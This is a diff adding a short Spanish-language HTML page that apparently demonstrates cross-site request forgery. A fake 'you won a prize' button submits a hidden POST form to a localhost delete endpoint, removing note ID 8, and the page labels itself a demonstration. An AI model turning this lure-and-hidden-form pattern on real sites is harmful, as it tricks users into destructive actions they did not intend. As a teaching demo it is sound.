@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Ataque CSRF</title>
+</head>
+<body>
+    <h1>🎉 ¡Felicidades! Has ganado un premio</h1>
+    <p>Haz clic en el botón para reclamarlo</p>
+
+    <form id="csrf-form" action="http://localhost:8000/eliminar.php" method="POST">
+        <input type="hidden" name="id" value="8">
+    </form>
+
+    <button onclick="document.getElementById('csrf-form').submit();">Reclamar premio</button>
+
+    <p style="color:red; font-size:12px; margin-top:20px;">
+        (Esto es una demostración de ataque CSRF. La nota con ID=8 será eliminada.)
+    </p>
+</body>
+</html>
